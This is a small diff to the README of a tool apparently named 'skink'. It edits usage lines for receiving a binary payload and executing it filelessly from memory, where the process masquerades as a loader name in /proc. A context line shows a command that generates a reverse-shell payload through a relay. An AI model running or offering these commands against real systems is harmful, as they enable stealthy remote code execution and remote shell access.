@@ -270,7 +270,7 @@ Receive a binary payload and execute it directly from memory — no disk
 artifact on Linux (uses `memfd_create` + `execveat`):
 
 ```bash
-skink receive --code XXX --memexec --yes
+SKINK_SECRET=XXX skink --memexec --yes
 ```
 
 On Linux the process appears as `/memfd:ld-linux.so.2` in `/proc`. On other
@@ -794,6 +794,7 @@ skink tunnel --config skink-tunnel.yaml --watch   # load + hot-reload on changes
 
 Generate standalone deployable binaries with baked-in relay configuration.
 No config files or env vars at runtime — everything is compiled into the binary.
+**Must be run from within the skink source tree** (directory containing `go.mod`).
 
 ```bash
 skink payload shell --relay relay:9090 --pass SECRET          # reverse shell
